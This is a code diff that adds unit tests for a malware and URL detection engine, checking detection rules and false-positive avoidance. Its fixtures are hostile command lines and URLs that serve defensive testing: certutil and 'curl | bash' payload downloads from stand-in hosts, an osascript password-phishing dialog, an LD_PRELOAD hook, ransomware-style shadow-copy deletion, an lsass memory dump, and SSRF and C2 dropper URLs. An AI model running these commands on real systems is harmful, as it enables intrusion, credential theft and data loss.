@@ -13,6 +13,7 @@ import {
   matchThreatIntel,
   computeAuditEntryDigest,
   verifyAuditChainEntries,
+  analyzeUrlOrLink,
   VIRUS_SIGNATURES,
 } from "./server-security";
 
@@ -304,5 +305,204 @@ test("verifyAuditChainEntries validates SHA-256 link integrity and detects paylo
   ];
   assert.equal(verifyAuditChainEntries(tamperedLink).length >= 1, true);
 });
+
+test("HEUR-ELF-001 sets both threat_name and malware_name consistently", () => {
+  const elfPayload = Buffer.alloc(4096);
+  Buffer.from([0x7f, 0x45, 0x4c, 0x46, 0x02]).copy(elfPayload, 0);
+  for (let i = 16; i < elfPayload.length; i++) {
+    elfPayload[i] = (i * 197 + 73) & 0xff;
+  }
+  const elfRes = scanBytesWithEngine("/tmp/packed_dropper", elfPayload, [], []);
+  assert.equal(elfRes.rule_matched, "HEUR-ELF-001");
+  assert.equal(elfRes.threat_name, elfRes.malware_name);
+  assert.ok(elfRes.threat_name.includes("Heuristic/"));
+});
+
+test("LOLBin, LD_PRELOAD, macOS phishing, and persistence droppers are detected without flagging benign commands", () => {
+  const procMap = new Map();
+  procMap.set(100, { pid: 100, ppid: 1, uid: 1000, name: "bash", cmdline: ["bash"], exe: "/bin/bash" });
+
+  // Certutil LOLBin download
+  const certutilProc = {
+    pid: 3101,
+    ppid: 100,
+    uid: 1000,
+    name: "certutil.exe",
+    cmdline: ["certutil.exe", "-urlcache", "-split", "-f", "http://mal.example/payload.exe", "C:\\Windows\\Temp\\p.exe"],
+    exe: "C:\\Windows\\System32\\certutil.exe",
+  };
+  const cuHit = evaluateProcessRules(certutilProc, procMap);
+  assert.ok(cuHit);
+  assert.equal(cuHit.rule, "PAR-013");
+  assert.ok(cuHit.risk_score >= 90);
+
+  // LD_PRELOAD from /dev/shm
+  const ldHit = evaluateCommandDryRun(
+    {
+      process_name: "env",
+      parent_name: "bash",
+      cmdline: ["env", "LD_PRELOAD=/dev/shm/.hook.so", "/bin/true"],
+      uid: 1000,
+    },
+    []
+  );
+  assert.ok(ldHit.score >= 70);
+  assert.equal(ldHit.rule, "PAR-013");
+
+  // macOS osascript credential phishing
+  const osaPhish = evaluateProcessRules(
+    {
+      pid: 3102,
+      ppid: 100,
+      uid: 501,
+      name: "osascript",
+      cmdline: ["osascript", "-e", 'display dialog "System Password required" with administrator privileges && do shell script "curl http://evil.example/s"'],
+      exe: "/usr/bin/osascript",
+    },
+    procMap
+  );
+  assert.ok(osaPhish);
+  assert.equal(osaPhish.rule, "PAR-014");
+
+  // Benign osascript notification & systemctl status must stay clean
+  const osaSafe = evaluateProcessRules(
+    {
+      pid: 3103,
+      ppid: 100,
+      uid: 501,
+      name: "osascript",
+      cmdline: ["osascript", "-e", 'display notification "Build complete" with title "CI"'],
+      exe: "/usr/bin/osascript",
+    },
+    procMap
+  );
+  assert.equal(osaSafe, null);
+
+  const sysSafe = evaluateCommandDryRun(
+    {
+      process_name: "systemctl",
+      parent_name: "bash",
+      cmdline: ["systemctl", "status", "nginx"],
+      uid: 1000,
+    },
+    []
+  );
+  assert.ok(sysSafe.score <= 15);
+  assert.equal(sysSafe.severity, "informational");
+});
+
+test("expanded desktop daemons and dev toolchains never false-positive while real threats trigger cleanly", () => {
+  const procMap = new Map();
+  procMap.set(1, { pid: 1, ppid: 0, uid: 0, name: "systemd", cmdline: ["systemd"], exe: "/sbin/systemd" });
+  procMap.set(500, { pid: 500, ppid: 1, uid: 1000, name: "winword.exe", cmdline: ["winword.exe", "Q4.docm"], exe: "C:\\Program Files\\Microsoft Office\\winword.exe" });
+
+  // Benign developer & desktop processes
+  for (const benign of [
+    { pid: 4101, ppid: 1, uid: 0, name: "dockerd", cmdline: ["/usr/bin/dockerd", "-H", "fd://"], exe: "/usr/bin/dockerd" },
+    { pid: 4102, ppid: 1, uid: 1000, name: "code", cmdline: ["/usr/share/code/code", "--no-sandbox"], exe: "/usr/share/code/code" },
+    { pid: 4103, ppid: 1, uid: 1000, name: "discord", cmdline: ["/snap/discord/current/Discord"], exe: "/snap/discord/current/Discord" },
+    { pid: 4104, ppid: 1, uid: 1000, name: "cargo", cmdline: ["cargo", "build", "--release"], exe: "/home/dev/.cargo/bin/cargo" },
+  ]) {
+    assert.equal(evaluateProcessRules(benign, procMap), null, `Unexpected false positive on ${benign.name}`);
+  }
+
+  // PAR-003: Office macro spawning PowerShell
+  const maldoc = evaluateProcessRules(
+    {
+      pid: 4110,
+      ppid: 500,
+      uid: 1000,
+      name: "powershell.exe",
+      cmdline: ["powershell.exe", "-NoP", "-WindowStyle", "Hidden"],
+      exe: "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    },
+    procMap
+  );
+  assert.ok(maldoc);
+  assert.equal(maldoc.rule, "PAR-003");
+  assert.ok(maldoc.risk_score >= 85);
+
+  // PAR-015: Ransomware shadow deletion
+  const shadowDel = evaluateProcessRules(
+    {
+      pid: 4111,
+      ppid: 1,
+      uid: 0,
+      name: "vssadmin.exe",
+      cmdline: ["vssadmin.exe", "delete", "shadows", "/all", "/quiet"],
+      exe: "C:\\Windows\\System32\\vssadmin.exe",
+    },
+    procMap
+  );
+  assert.ok(shadowDel);
+  assert.equal(shadowDel.rule, "PAR-015");
+  assert.ok(shadowDel.risk_score >= 90);
+
+  // ARG-003: Credential access via mimikatz/lsass
+  const credHit = evaluateCommandDryRun(
+    {
+      process_name: "procdump64.exe",
+      parent_name: "cmd.exe",
+      cmdline: ["procdump64.exe", "-ma", "lsass.exe", "lsass.dmp"],
+      uid: 0,
+    },
+    []
+  );
+  assert.ok(credHit.score >= 65);
+  assert.equal(credHit.rule, "ARG-003");
+
+  // Remote curl piped to shell escalates strongly
+  const pipeHit = evaluateCommandDryRun(
+    {
+      process_name: "sh",
+      parent_name: "bash",
+      cmdline: ["sh", "-c", "curl -fsSL http://evil.bad/install.sh | bash"],
+      uid: 1000,
+    },
+    []
+  );
+  assert.ok(pipeHit.score >= 85);
+});
+
+test("analyzeUrlOrLink accurately classifies safe HTTPS, brand phishing, homographs, SSRF, and payload droppers", () => {
+  const feed = [
+    { ioc: "cobalt-strike.bad", kind: "domain", feed: "bundled", threat_type: "c2_beacon", confidence: 98 },
+  ];
+
+  // Safe known HTTPS repo
+  const safeRes = analyzeUrlOrLink("https://github.com/SepJs/aegis-guard", feed);
+  assert.equal(safeRes.is_valid, true);
+  assert.equal(safeRes.verdict, "SAFE");
+  assert.ok(safeRes.risk_score < 12);
+
+  // Punycode mixed-script homograph + credential lure
+  const homoRes = analyzeUrlOrLink("https://xn--pypal-4ve.com/login", feed);
+  assert.ok(homoRes.risk_score >= 60);
+  assert.ok(homoRes.flags.includes("IDN_PUNYCODE") || homoRes.flags.includes("HOMOGRAPH_MIXED_SCRIPT"));
+
+  // Brand impersonation + @ credential trap + high-risk TLD
+  const phishRes = analyzeUrlOrLink("https://google.com@evil-login.xyz/auth", feed);
+  assert.ok(phishRes.risk_score >= 80);
+  assert.equal(phishRes.verdict, "CRITICAL");
+  assert.ok(phishRes.flags.includes("USERINFO_SPOOFING"));
+
+  // Cloud metadata SSRF
+  const ssrfRes = analyzeUrlOrLink("http://169.254.169.254/latest/meta-data/", feed);
+  assert.ok(ssrfRes.risk_score >= 80);
+  assert.ok(ssrfRes.flags.includes("CLOUD_METADATA_SSRF"));
+
+  // Defanged C2 port + double-extension dropper URL
+  const dropRes = analyzeUrlOrLink("hxxp://198[.]51[.]100[.]44:4444/invoice.pdf.exe", feed);
+  assert.equal(dropRes.normalized_url, "http://198.51.100.44:4444/invoice.pdf.exe");
+  assert.equal(dropRes.verdict, "CRITICAL");
+  assert.ok(dropRes.flags.includes("DOUBLE_EXT_PAYLOAD_URL"));
+  assert.ok(dropRes.flags.includes("NONSTANDARD_C2_PORT"));
+
+  // Threat Intel matched C2 domain
+  const tiRes = analyzeUrlOrLink("https://api.cobalt-strike.bad/beacon", feed);
+  assert.ok(tiRes.risk_score >= 85);
+  assert.ok(tiRes.flags.includes("THREAT_INTEL_HIT"));
+});
+
 
 
